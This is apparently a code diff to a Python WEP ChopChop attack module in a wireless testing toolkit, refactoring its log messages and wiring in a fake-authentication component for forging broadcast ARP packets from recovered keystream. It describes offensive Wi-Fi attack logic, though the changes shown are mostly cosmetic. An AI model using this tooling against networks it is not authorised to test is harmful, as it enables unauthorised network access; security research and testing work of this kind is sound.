@@ -38,8 +38,7 @@ Either way the output is a forged broadcast ARP (we only need ~40 keystream
 bytes for the IV) handed to replay, the seed type only changes how the head is
 recovered.
 
-Lifecycle mirrors WepFragmentation (start/stop/state, on_forged_arp, keep-
-retrying). The campaign pauses replay before running this and resumes it on
+Lifecycle: start/stop/state, on_forged_arp, keep-retrying. The campaign pauses replay before running this and resumes it on
 success with the forged ARP.
 """
 
@@ -56,6 +55,7 @@ from wifit3.models import AccessPoint
 from wifit3.dot11 import str_to_mac
 from wifit3.dot11.mac import header_len
 from wifit3.campaigns import treelog
+from wifit3.campaigns.wep.fake_auth import WepFakeAuth
 from wifit3.dot11.wep.crypto import (
     CRC32_RESIDUE,
     arp_request_plaintext,
@@ -94,10 +94,6 @@ _IP_MAX_WALL = 12
 _SENTINEL = 256
 
 
-async def _always_associated() -> bool:
-    return True
-
-
 class WepChopChop:
     """ChopChop daemon: chop a captured ARP byte-by-byte against the AP's relay →
     recover keystream → forge a broadcast ARP → hand to replay."""
@@ -120,7 +116,7 @@ class WepChopChop:
         store,
         source_mac: bytes,
         on_forged_arp: Callable[[bytes], None],
-        ensure_associated: Optional[Callable[[], Awaitable[bool]]] = None,
+        fake_auth: WepFakeAuth,
         log_callback: Optional[Callable[[str], None]] = None,
         sender_ip: bytes = bytes([192, 168, 1, 123]),
         target_ip: bytes = bytes([192, 168, 1, 1]),
@@ -135,7 +131,7 @@ class WepChopChop:
         self._on_forged_arp = on_forged_arp
         # Awaited before a guess sweep: authenticates lazily (True iff
         # associated). We spam 256 frames per byte, so re-auth on demand.
-        self._ensure_associated = ensure_associated or _always_associated
+        self.fake_auth = fake_auth
         self._log = log_callback or (lambda _m: None)
         self._sender_ip = sender_ip
         self._target_ip = target_ip
@@ -211,12 +207,8 @@ class WepChopChop:
             self._cur_iv, self._cur_keyid, self._cur_cipher = iv, keyid, cipher
             self._bytes_done = 0
             self._bytes_total = len(cipher) - _CHOP_FLOOR
-            # Group header (plain) + a detail branch
-            self._log("[bold cyan]ChopChop:[/bold cyan] forging packet…")
-            self._log(treelog.branch(
-                f"[dim]{len(cipher)}B cipher, ~{self._bytes_total} bytes to "
-                f"recover[/dim]"
-            ))
+            self._log(treelog.branch(f"[cyan bold]ChopChop[/]: forging an ARP "
+                                     f"[dim]({len(cipher)} B cipher, ~{self._bytes_total} B to recover)[/dim]"))
             return cipher
         return None
 
@@ -239,10 +231,8 @@ class WepChopChop:
             self._maybe_heartbeat()
             guess = await self._probe(body)
             if guess == _SENTINEL:
-                self._log(treelog.leaf_fail(
-                    "[red]AP forwards bad-ICV frames[/red] [dim](not vulnerable "
-                    "to chopchop in this mode)[/dim]"
-                ))
+                self._log(treelog.branch(treelog.on_orange("ChopChop failed")
+                                         + " [dim](AP forwards bad-ICV frames)[/dim]"))
                 return None
             if guess is None:
                 break                      # the drop-short wall
@@ -286,7 +276,7 @@ class WepChopChop:
     async def _await_assoc(self) -> bool:
         """Don't burn guesses while de-associated: (lazily) authenticate first;
         ensure_associated() retries internally before giving up."""
-        return self._active and await self._ensure_associated()
+        return self._active and await self.fake_auth.ensure_associated()
 
     async def _sweep_for_relay(self, candidate) -> Optional[int]:
         """Blast a rolling stream of guess-tagged frames and return the guess
@@ -380,10 +370,7 @@ class WepChopChop:
                     # The wall left an un-brute-forceable gap, the AP went quiet,
                     # or it isn't vulnerable: blacklist this seed, try another.
                     # Keep retrying (never auto-stop), per the design.
-                    self._log(treelog.leaf_fail(
-                        "[yellow]couldn't recover from this seed[/yellow] "
-                        "[dim](trying another)[/dim]"
-                    ))
+                    self._log(treelog.branch(treelog.on_orange("Seed failed") + " [dim](trying another)[/dim]"))
                     self._tried.add(self._cur_iv)
                     continue
                 self._succeed(forged)
@@ -441,10 +428,7 @@ class WepChopChop:
         # ---- IP (any broadcast IP datagram): header reconstruction ----
         if wall_l <= _IP_MAX_WALL:
             if wall_l > _CHOP_FLOOR:
-                self._log(treelog.branch(
-                    "[dim]not an ARP: reconstructing the IP header "
-                    "(offline CRC search)…[/dim]"
-                ))
+                self._log(treelog.branch("[cyan bold]ChopChop[/]: not an ARP, rebuilding the IP header"))
             totlen = n - 12                # IP datagram length (see module notes)
             base = _KNOWN_SNAP + _ETHERTYPE_IP                  # bytes 0..7
             vihl_range = range(0x40, 0x50) if wall_l > 8 else (0x45,)
@@ -463,10 +447,7 @@ class WepChopChop:
         the AP: forge our (fully-known-plaintext) ARP, vary cipher[p] over 256
         tagged candidates, and read back the one that relays. ``ks`` must be
         known for every forged-ARP position except ``p``."""
-        self._log(treelog.branch(
-            "[dim]drop-short wall: recovering the boundary byte from the AP "
-            "(256 forged ARPs)…[/dim]"
-        ))
+        self._log(treelog.branch("[cyan bold]ChopChop[/]: recovering the boundary byte [dim](256 forged ARPs)[/dim]"))
         plain = arp_request_plaintext(
             sender_mac=self.source_mac,
             sender_ip=self._sender_ip, target_ip=self._target_ip,
@@ -500,9 +481,7 @@ class WepChopChop:
 
     def _succeed(self, forged: bytes) -> None:
         self._set_state("success")
-        self._log(treelog.leaf_ok(
-            "[bold green]ChopChop packet forged[/bold green] [dim](broadcast ARP)[/dim]"
-        ))
+        self._log(treelog.branch("[cyan bold]ChopChop[/]: [green]ARP forged[/green]"))
         # Immediate handoff (mirrors frag): stop, hand the forged ARP over.
         self._active = False
         self.iface.unregister_rx_callback(self._rx_cb)
@@ -515,7 +494,7 @@ class WepChopChop:
 
     def _set_state(self, state: str) -> None:
         if state == "seeding" and self.state != "seeding":
-            self._log("[bold cyan]ChopChop:[/bold cyan] waiting for ARP or IP frame…")
+            self._log(treelog.branch("[cyan bold]ChopChop[/]: waiting for an ARP or IP frame…"))
         self.state = state
 
     def _maybe_heartbeat(self) -> None:
@@ -524,7 +503,4 @@ class WepChopChop:
             return
         self._last_heartbeat = now
         if self.state == "chopping":
-            self._log(treelog.branch(
-                f"[dim]byte[/dim] {self._bytes_done}/{self._bytes_total}"
-                f" [dim]recovered…[/dim]"
-            ))
+            self._log(treelog.branch(f"[cyan bold]ChopChop[/]: {self._bytes_done}/{self._bytes_total} bytes recovered"))
